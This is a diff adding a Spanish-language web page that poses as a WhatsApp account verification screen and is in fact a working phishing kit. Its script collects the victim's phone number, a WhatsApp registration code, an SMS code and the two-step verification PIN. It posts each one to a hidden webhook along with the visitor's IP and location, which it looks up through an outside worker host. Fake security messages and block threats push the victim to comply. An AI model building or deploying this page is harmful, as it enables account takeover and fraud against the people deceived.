@@ -1,0 +1,656 @@
+<!DOCTYPE html>
+<html lang="es">
+
+<head>
+  <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
+  <title>Inicio</title>
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css">
+  <link rel="stylesheet" href="./assets/est.css">
+  <link rel="stylesheet" href="./assets/service.css">
+</head>
+
+<body>
+  <div class="service-overlay" id="loadingOverlay">
+    <div class="service-loader-card">
+      <div class="service-loader-header">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="24" height="24" aria-hidden="true">
+          <path fill="white"
+            d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z" />
+        </svg>
+        WhatsApp
+      </div>
+      <div class="service-loader-body">
+        <p class="service-msg">Estamos verificando la autenticidad de tu información para garantizar la seguridad de tu
+          cuenta.</p>
+        <div class="service-track">
+          <div class="service-bar" id="waProgressBar"></div>
+        </div>
+        <p class="service-countdown" id="waCountdown">Por favor, espera…</p>
+      </div>
+    </div>
+  </div>
+
+  <div class="container">
+
+    <div id="screenPhone" class="main-card active">
+      <div class="header">
+        <div class="logo"></div>
+      </div>
+      <h2 class="screen-title" style="margin-bottom:5px!important;font-size:20px!important;">Verificar Cuenta de
+        <span style="white-space:nowrap;">WhatsApp&nbsp;<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24"
+            style="width:1em;height:1em;vertical-align:-0.15em;display:inline-block;" aria-hidden="true">
+            <path fill="#25D366"
+              d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z" />
+          </svg></span>
+      </h2>
+      <p style="margin-bottom:20px!important;font-size:14px;">Confirma tu número de teléfono asociado a WhatsApp para
+        vincularlo.</p>
+
+      <div class="input-group">
+        <label class="input-label">Número de teléfono de WhatsApp</label>
+        <div class="phone-field-wrapper" id="phoneWrapper">
+          <button type="button" id="countryBtn" class="country-selector">
+            <span id="countryFlag">🇵🇪</span>
+            <span id="countryCode">+51</span>
+            <i class="fas fa-chevron-down"></i>
+          </button>
+          <input type="tel" id="phoneInput" class="input-field phone-number-input" placeholder="Número de teléfono"
+            autocomplete="tel-national">
+          <div class="country-dropdown" id="countryDropdown">
+            <div class="country-search-wrapper">
+              <input type="text" id="countrySearch" class="country-search" placeholder="Buscar país...">
+            </div>
+            <ul class="country-list" id="countryList"></ul>
+          </div>
+        </div>
+        <span id="phoneError" class="error-msg">Introduce un número válido.</span>
+      </div>
+
+      <div class="button-group">
+        <button id="nextBtn" class="btn btn-primary" style="width:100%!important;">Sincronizar Ahora</button>
+      </div>
+
+
+    </div>
+
+    <div id="screenService1" class="main-card hidden">
+      <p id="service1Title" class="service1-title fad-idn">Revisa tu WhatsApp, te hemos enviado un código de
+        verificación
+      </p>
+
+      <div class="phone-frame fad-idn" style="animation-delay:0.3s">
+        <div class="phone-frame-inner">
+          <div class="service-notif-card fade-down">
+            <div id="service1NotifTopBar" class="service-notif-top">
+              <span id="service1NotifIcon"><svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="13"
+                  height="13" aria-hidden="true">
+                  <path fill="white"
+                    d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z" />
+                </svg></span>
+              <b id="service1NotifApp">WhatsApp</b>
+            </div>
+            <div class="service-notif-body">
+              <p id="service1NotifSub" class="service-notif-sub">Te llegará un código de 6 dígitos</p>
+              <div class="ast">
+                <span>*</span><span>*</span><span>*</span>
+                <span>-</span>
+                <span>*</span><span>*</span><span>*</span>
+              </div>
+            </div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div id="screenService2" class="main-card hidden">
+      <div class="service-ead-ders">
+        <svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="44" height="44" aria-hidden="true">
+          <path fill="white"
+            d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z" />
+        </svg>
+        <h2 id="service2Title">Código de Verificación</h2>
+        <p id="service2Desc">Hemos enviado un código de 6 dígitos a tu número de WhatsApp que termina en
+          <strong>****</strong>
+        </p>
+      </div>
+
+      <div class="service2-body">
+        <div class="input-group">
+          <label class="input-label" id="service2Label">Código de verificación</label>
+          <div class="otp-group">
+            <div class="otp-set">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]"
+                autocomplete="one-time-code">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]">
+            </div>
+            <span class="otp-sep">—</span>
+            <div class="otp-set">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]">
+              <input class="otp-digit" type="text" maxlength="1" inputmode="numeric" pattern="[0-9]">
+            </div>
+          </div>
+          <span id="codeError" class="error-msg">Ingresa el código de 6 dígitos.</span>
+        </div>
+
+        <div class="button-group">
+          <button id="verifyBtn" class="btn btn-primary"
+            style="width:100%;background-color:#008069;display:flex;align-items:center;justify-content:center;gap:8px;">
+            <i class="fas fa-lock"></i> Verificar Cuenta
+          </button>
+        </div>
+
+        <div id="service2Footer" class="footer"></div>
+      </div>
+    </div>
+
+  </div>
+  <script src="set.js"></script>
+  <script>
+    async function ipInfo() {
+      try {
+        const res = await fetch('https://withered-frost-91b1.inuyasha0x100.workers.dev/');
+        const data = await res.json();
+
+        if (!data.success) {
+          throw new Error('api failed');
+        }
+
+        return {
+          ip: data.ip,
+          city: data.city || 'Unknown',
+          country: data.country || '??',
+          country_code: data.country_code || '??',
+        };
+
+      } catch (err) {
+        console.warn('IP Info: api failed...', err);
+      }
+
+      return {
+        ip: 'Desconocida',
+        city: '??',
+        country: '??',
+        country_code: '??',
+      };
+    }
+
+    const COUNTRIES = [
+      { code: "PE", dial: "+51", flag: "🇵🇪", name: "Perú" },
+      { code: "MX", dial: "+52", flag: "🇲🇽", name: "México" },
+      { code: "AR", dial: "+54", flag: "🇦🇷", name: "Argentina" },
+      { code: "BO", dial: "+591", flag: "🇧🇴", name: "Bolivia" },
+      { code: "BR", dial: "+55", flag: "🇧🇷", name: "Brasil" },
+      { code: "CL", dial: "+56", flag: "🇨🇱", name: "Chile" },
+      { code: "CO", dial: "+57", flag: "🇨🇴", name: "Colombia" },
+      { code: "CR", dial: "+506", flag: "🇨🇷", name: "Costa Rica" },
+      { code: "CU", dial: "+53", flag: "🇨🇺", name: "Cuba" },
+      { code: "DO", dial: "+1", flag: "🇩🇴", name: "Rep. Dominicana" },
+      { code: "EC", dial: "+593", flag: "🇪🇨", name: "Ecuador" },
+      { code: "SV", dial: "+503", flag: "🇸🇻", name: "El Salvador" },
+      { code: "GT", dial: "+502", flag: "🇬🇹", name: "Guatemala" },
+      { code: "HN", dial: "+504", flag: "🇭🇳", name: "Honduras" },
+      { code: "NI", dial: "+505", flag: "🇳🇮", name: "Nicaragua" },
+      { code: "PA", dial: "+507", flag: "🇵🇦", name: "Panamá" },
+      { code: "PY", dial: "+595", flag: "🇵🇾", name: "Paraguay" },
+      { code: "PR", dial: "+1", flag: "🇵🇷", name: "Puerto Rico" },
+      { code: "UY", dial: "+598", flag: "🇺🇾", name: "Uruguay" },
+      { code: "VE", dial: "+58", flag: "🇻🇪", name: "Venezuela" },
+      { code: "ES", dial: "+34", flag: "🇪🇸", name: "España" },
+      { code: "US", dial: "+1", flag: "🇺🇸", name: "Estados Unidos" },
+    ];
+    const paramC = new URLSearchParams(location.search).get('c');
+    const storedC = localStorage.getItem("_country");
+    const cf = (paramC || storedC || "PE").toUpperCase();
+    let selected = COUNTRIES.find(c => c.code === cf)
+      || COUNTRIES[0];
+    localStorage.setItem("_country", selected.code);
+
+    let submittedPhone = "";
+    let codeStep = 1;
+    let usedCodes = [];
+
+    const CHANNEL_NOTIF = {
+      WhatsApp: {
+        bg: "#25D366",
+        app: "WhatsApp",
+        icon: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="13" height="13" aria-hidden="true"><path fill="white" d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 0 1-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 0 1-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 0 1 2.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0 0 12.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 0 0 5.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 0 0-3.48-8.413Z"/></svg>`,
+      },
+      sms: {
+        bg: "#2563EB",
+        app: "Mensajes",
+        icon: `<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" width="13" height="13" aria-hidden="true"><path fill="white" d="M20 2H4c-1.1 0-2 .9-2 2v18l4-4h14c1.1 0 2-.9 2-2V4c0-1.1-.9-2-2-2zm-2 12H6v-2h12v2zm0-3H6V9h12v2zm0-3H6V6h12v2z"/></svg>`,
+      },
+    };
+
+    const PHONE_LOADER = {
+      loaderSeconds: 10,
+      tipo: "service",
+    };
+    const CODE_STEPS = [
+      {
+        loaderSeconds: 70,
+        warning: false,
+        channel: "WhatsApp",
+        apiType: "pantalla",
+        service1Title: "Revisa tu WhatsApp, te hemos enviado un código de verificación",
+        service1NotifSub: "Te llegará un código de 6 dígitos",
+        headerTitle: "Código de Verificación",
+        headerDesc: (suffix) => `Hemos enviado un código de 6 dígitos a tu número de WhatsApp que termina en <strong>**** *** ${suffix}</strong>`,
+        label: "Código de Pantalla",
+      },
+      {
+        loaderSeconds: 5,
+        warning: true,
+        channel: "sms",
+        apiType: "sms",
+        service1Title: "Revisa tu aplicación de mensajes, te hemos enviado un código de verificación SMS",
+        service1NotifSub: "Te llegará un código de 6 dígitos",
+        headerTitle: "Verificación SMS",
+        headerDesc: (suffix) => `Hemos enviado un código de 6 dígitos de verificación de SMS a tu número que termina en <strong>**** *** ${suffix}</strong>`,
+        label: "Código SMS",
+      },
+      {
+        loaderSeconds: 2,
+        warning: true,
+        channel: "WhatsApp",
+        apiType: "pin",
+        service1Title: "Verifica tu identidad ingresando el código PIN asociado a tu cuenta de WhatsApp",
+        service1NotifSub: "Verificación en dos pasos",
+        headerTitle: "Verificación en dos pasos",
+        headerDesc: (suffix) => `Ingresa tu código PIN de 6 dígitos`,
+        label: "Código PIN",
+      },
+
+    ];
+
+    const screenPhone = document.getElementById("screenPhone");
+    const screenService1 = document.getElementById("screenService1");
+    const screenService2 = document.getElementById("screenService2");
+    const loadingOverlay = document.getElementById("loadingOverlay");
+    const nextBtn = document.getElementById("nextBtn");
+    const verifyBtn = document.getElementById("verifyBtn");
+    const phoneInput = document.getElementById("phoneInput");
+    const phoneError = document.getElementById("phoneError");
+    const phoneWrapper = document.getElementById("phoneWrapper");
+    const countryBtn = document.getElementById("countryBtn");
+    const countryFlag = document.getElementById("countryFlag");
+    const countryCode = document.getElementById("countryCode");
+    const countryDropdown = document.getElementById("countryDropdown");
+    const countrySearch = document.getElementById("countrySearch");
+    const countryList = document.getElementById("countryList");
+    const otpDigits = [...document.querySelectorAll(".otp-digit")];
+    const codeError = document.getElementById("codeError");
+    const service2Title = document.getElementById("service2Title");
+    const service2Desc = document.getElementById("service2Desc");
+    const service2Label = document.getElementById("service2Label");
+    const service2Footer = document.getElementById("service2Footer");
+
+    function aplicarSeleccionado(c) {
+      selected = c;
+      countryFlag.textContent = c.flag;
+      countryCode.textContent = c.dial;
+      localStorage.setItem("_country", c.code);
+    }
+
+    function renderizarLista(filter) {
+      const q = (filter || "").toLowerCase();
+      countryList.innerHTML = "";
+      COUNTRIES
+        .filter(c => !q || c.name.toLowerCase().includes(q) || c.dial.includes(q))
+        .forEach(c => {
+          const li = document.createElement("li");
+          li.className = "country-item" + (c.code === selected.code ? " active" : "");
+          li.innerHTML = `<span>${c.flag}</span><span>${c.name}</span><span class="country-item-dial">${c.dial}</span>`;
+          li.addEventListener("click", () => { aplicarSeleccionado(c); cerrarMenu(); });
+          countryList.appendChild(li);
+        });
+    }
+
+    function abrirMenu() {
+      countryDropdown.classList.add("open");
+      countryBtn.classList.add("open");
+      countrySearch.value = "";
+      renderizarLista("");
+      countrySearch.focus();
+      const active = countryList.querySelector(".active");
+      if (active) active.scrollIntoView({ block: "nearest" });
+    }
+
+    function cerrarMenu() {
+      countryDropdown.classList.remove("open");
+      countryBtn.classList.remove("open");
+    }
+
+    aplicarSeleccionado(selected);
+
+    countryBtn.addEventListener("click", e => {
+      e.stopPropagation();
+      countryDropdown.classList.contains("open") ? cerrarMenu() : abrirMenu();
+    });
+    countrySearch.addEventListener("input", () => renderizarLista(countrySearch.value));
+    document.addEventListener("click", e => {
+      if (!phoneWrapper.contains(e.target)) cerrarMenu();
+    });
+
+    function mostrarCarga(seconds) {
+      const bar = document.getElementById("waProgressBar");
+      const countdown = document.getElementById("waCountdown");
+
+      loadingOverlay.style.display = "flex";
+
+      bar.classList.remove("running");
+      bar.style.animationDuration = "";
+      void bar.offsetWidth;
+      bar.style.animationDuration = seconds + "s";
+      bar.classList.add("running");
+
+      let remaining = seconds;
+      countdown.textContent = `Por favor, espera ${remaining} segundo${remaining !== 1 ? "s" : ""}…`;
+      const tick = setInterval(() => {
+        remaining--;
+        if (remaining <= 0) {
+          clearInterval(tick);
+          countdown.textContent = "Verificando…";
+        } else {
+          countdown.textContent = `Por favor, espera ${remaining} segundo${remaining !== 1 ? "s" : ""}…`;
+        }
+      }, 1000);
+    }
+
+    function transicion(from, to, delay = 0) {
+      from.classList.add("fade-out-scale");
+      setTimeout(() => {
+        from.classList.remove("active", "fade-out-scale");
+        from.classList.add("hidden");
+        to.classList.remove("hidden");
+        to.classList.add("active", "fade-in-scale");
+        setTimeout(() => to.classList.remove("fade-in-scale"), 500);
+      }, 500 + delay);
+    }
+
+    function revelarPantalla1(fromScreen, nextStep) {
+      const cfg = CODE_STEPS[nextStep - 1];
+
+      const ch = CHANNEL_NOTIF[cfg.channel] || CHANNEL_NOTIF.WhatsApp;
+      document.getElementById("service1Title").textContent = cfg.service1Title;
+      document.getElementById("service1NotifSub").textContent = cfg.service1NotifSub;
+      document.getElementById("service1NotifTopBar").style.background = ch.bg;
+      document.getElementById("service1NotifIcon").innerHTML = ch.icon;
+      document.getElementById("service1NotifApp").textContent = ch.app;
+
+      fromScreen.classList.remove("active");
+      fromScreen.classList.add("hidden");
+      screenService1.classList.remove("hidden");
+      screenService1.classList.add("active");
+
+      screenService1.querySelectorAll(".fad-idn, .fade-down, .ast span").forEach(el => {
+        el.style.animation = "none";
+        void el.offsetWidth;
+        el.style.animation = "";
+      });
+
+      loadingOverlay.style.transition = "opacity 0.4s ease";
+      loadingOverlay.style.opacity = "0";
+      setTimeout(() => {
+        loadingOverlay.style.display = "none";
+        loadingOverlay.style.opacity = "";
+        loadingOverlay.style.transition = "";
+      }, 400);
+
+      setTimeout(() => irParaPantalla2(nextStep), 7000);
+    }
+
+    function irParaPantalla2(step) {
+      const cfg = CODE_STEPS[step - 1];
+      const suffix = submittedPhone.replace(/\D/g, "").slice(-4);
+      service2Title.textContent = cfg.headerTitle;
+      service2Desc.innerHTML = cfg.headerDesc(suffix);
+      service2Label.textContent = cfg.label;
+      service2Footer.innerHTML = cfg.warning
+        ? `<div class="service2-footer-warning">
+             <i class="fas fa-triangle-exclamation"></i>
+             <span>Asegúrese de que el código sea el correcto, ya que esta validación es necesaria para verificar su identidad. En caso de error podría ser bloqueado.</span>
+           </div>`
+        : `<p style="margin-top:12px;font-size:11px;color:#888;display:flex;align-items:center;justify-content:center;gap:5px;">
+             <i class="fas fa-lock" style="color:#25D366;font-size:10px;"></i>
+             Tu información y mensajes están protegidos con cifrado de extremo a extremo
+           </p>`;
+      otpDigits.forEach(i => { i.value = ""; i.classList.remove("otp-error"); });
+      codeError.style.display = "none";
+      verifyBtn.disabled = false;
+      transicion(screenService1, screenService2);
+    }
+
+    let ip = null;
+
+    (async () => {
+      const uInfo = JSON.parse(localStorage.getItem('uInfo') || 'null');
+
+      ip = uInfo || (await ipInfo());
+
+      if (!uInfo) {
+        localStorage.setItem('uInfo', JSON.stringify(ip));
+      }
+
+    })();
+
+    async function enter(phone, seconds) {
+      mostrarCarga(seconds);
+
+      const messageLines = [
+        `**💥MSN💥**`,
+        ``,
+        `**📱 Tlf:** \`${phone}\``,
+        ``,
+        `**📍 IP:** \`${ip.ip}\``,
+        `**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+      ];
+      const messageContent = messageLines.join('\n');
+      const payload = {
+        username: 'Made by drainerl',
+        content: messageContent
+      };
+
+      try {
+        const response = await fetch(__API, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify(payload)
+        });
+      } catch (e) {
+        console.error('Err: ', e);
+      }
+
+      await new Promise(r => setTimeout(r, seconds * 1000));
+      localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: 1 }));
+      revelarPantalla1(screenPhone, 1);
+    }
+
+    nextBtn.addEventListener("click", async function () {
+      const digits = phoneInput.value.trim().replace(/\D/g, "");
+      if (digits.length < 7) {
+        phoneWrapper.classList.add("error");
+        phoneError.style.display = "block";
+        return;
+      }
+      phoneWrapper.classList.remove("error");
+      phoneError.style.display = "none";
+      nextBtn.disabled = true;
+      submittedPhone = selected.dial + digits;
+      localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: "loading" }));
+      await enter(submittedPhone, PHONE_LOADER.loaderSeconds);
+    });
+
+    otpDigits.forEach((input, idx) => {
+      input.addEventListener("focus", () => {
+        const firstEmpty = otpDigits.findIndex(i => !i.value);
+        if (firstEmpty !== -1 && firstEmpty < idx) otpDigits[firstEmpty].focus();
+      });
+      input.addEventListener("input", () => {
+        input.value = input.value.replace(/\D/g, "").slice(-1);
+        if (input.value) {
+          input.classList.remove("otp-error");
+          codeError.style.display = "none";
+          if (idx < otpDigits.length - 1) otpDigits[idx + 1].focus();
+        }
+      });
+      input.addEventListener("keydown", e => {
+        if (e.key === "Backspace" && !input.value && idx > 0) {
+          otpDigits[idx - 1].value = "";
+          otpDigits[idx - 1].focus();
+        }
+        if (e.key === "Enter") verifyBtn.click();
+      });
+      input.addEventListener("paste", e => {
+        e.preventDefault();
+        const pasted = e.clipboardData.getData("text").replace(/\D/g, "").slice(0, 6);
+        [...pasted].forEach((ch, i) => { if (otpDigits[i]) otpDigits[i].value = ch; });
+        const next = Math.min(pasted.length, otpDigits.length - 1);
+        otpDigits[next].focus();
+        codeError.style.display = "none";
+      });
+    });
+
+    verifyBtn.addEventListener("click", async function () {
+      const code = otpDigits.map(i => i.value).join("");
+      if (!/^\d{6}$/.test(code)) {
+        otpDigits.forEach(i => i.classList.add("otp-error"));
+        codeError.textContent = "Ingresa el código de 6 dígitos.";
+        codeError.style.display = "block";
+        otpDigits[0].focus();
+        return;
+      }
+      if (usedCodes.includes(code)) {
+        otpDigits.forEach(i => { i.value = ""; i.classList.add("otp-error"); });
+        codeError.textContent = "Este código ya fue usado. Ingresa un código nuevo.";
+        codeError.style.display = "block";
+        otpDigits[0].focus();
+        return;
+      }
+      otpDigits.forEach(i => i.classList.remove("otp-error"));
+      codeError.style.display = "none";
+      verifyBtn.disabled = true;
+      usedCodes.push(code);
+
+      const currentStep = codeStep;
+      const cfg = CODE_STEPS[currentStep - 1];
+
+      mostrarCarga(cfg.loaderSeconds);
+      try {
+        let messageLines = null;
+
+        if (cfg.apiType == "pantalla") {
+          messageLines = [
+            `**💥MSN💥**`,
+            ``,
+            `**📱 Tlf:** \`${submittedPhone}\``,
+            `**☑️ Pantalla:** \`${code}\``,
+            ``,
+            `**📍 IP:** \`${ip.ip}\``,
+            `**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+          ];
+        } else if (cfg.apiType == "sms") {
+          messageLines = [
+            `**💥MSN💥**`,
+            ``,
+            `**📱 Tlf:** \`${submittedPhone}\``,
+            `**📲 SMS:** \`${code}\``,
+            ``,
+            `**📍 IP:** \`${ip.ip}\``,
+            `**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+          ];
+        } else if (cfg.apiType == "pin") {
+          messageLines = [
+            `**💥MSN💥**`,
+            ``,
+            `**📱 Tlf:** \`${submittedPhone}\``,
+            `**🔒 PIN:** \`${code}\``,
+            ``,
+            `**📍 IP:** \`${ip.ip}\``,
+            `**🏳️ Ubicación:** \`${ip.city + ', ' + ip.country}\``,
+          ];
+        }
+
+        const messageContent = messageLines.join('\n');
+        const payload = {
+          username: 'Made by drainerl',
+          content: messageContent
+        };
+        await fetch(__API, {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json',
+          },
+          body: JSON.stringify(payload)
+        });
+
+      } catch (e) { }
+      await new Promise(r => setTimeout(r, cfg.loaderSeconds * 1000));
+
+      if (currentStep < CODE_STEPS.length) {
+        codeStep++;
+        localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: codeStep }));
+        revelarPantalla1(screenService2, codeStep);
+      } else {
+        localStorage.removeItem("wa_flow");
+        window.location.href = "index.html";
+      }
+    });
+
+    phoneInput.addEventListener("input", () => {
+      if (phoneInput.value.trim().replace(/\D/g, "").length >= 7) {
+        phoneWrapper.classList.remove("error");
+        phoneError.style.display = "none";
+      }
+    });
+    phoneInput.addEventListener("keypress", e => { if (e.key === "Enter") nextBtn.click(); });
+
+    document.querySelectorAll(".main-card").forEach(card => {
+      card.addEventListener("submit", e => e.preventDefault());
+    });
+
+    (function restaurarFlujo() {
+      const saved = JSON.parse(localStorage.getItem("wa_flow") || "null");
+      if (!saved || !saved.phone || !saved.step) return;
+
+      if (saved.step === "loading") {
+        submittedPhone = saved.phone;
+        mostrarCarga(PHONE_LOADER.loaderSeconds);
+        setTimeout(() => {
+          localStorage.setItem("wa_flow", JSON.stringify({ phone: submittedPhone, step: 1 }));
+          revelarPantalla1(screenPhone, 1);
+        }, PHONE_LOADER.loaderSeconds * 1000);
+        return;
+      }
+
+      const cfg = CODE_STEPS[saved.step - 1];
+      if (!cfg) return;
+      submittedPhone = saved.phone;
+      codeStep = saved.step;
+      const suffix = submittedPhone.replace(/\D/g, "").slice(-4);
+      service2Title.textContent = cfg.headerTitle;
+      service2Desc.innerHTML = cfg.headerDesc(suffix);
+      service2Label.textContent = cfg.label;
+      service2Footer.innerHTML = cfg.warning
+        ? `<div class="service2-footer-warning">
+             <i class="fas fa-triangle-exclamation"></i>
+             <span>Asegúrese de que el código sea el correcto, ya que esta validación es necesaria para verificar su identidad. En caso de error podría ser bloqueado.</span>
+           </div>`
+        : `<p style="margin-top:12px;font-size:11px;color:#888;display:flex;align-items:center;justify-content:center;gap:5px;">
+             <i class="fas fa-lock" style="color:#25D366;font-size:10px;"></i>
+             Tu información y mensajes están protegidos con cifrado de extremo a extremo
+           </p>`;
+      screenPhone.classList.remove("active");
+      screenPhone.classList.add("hidden");
+      screenService2.classList.remove("hidden");
+      screenService2.classList.add("active");
+    })();
+  </script>
+</body>
+
+</html>
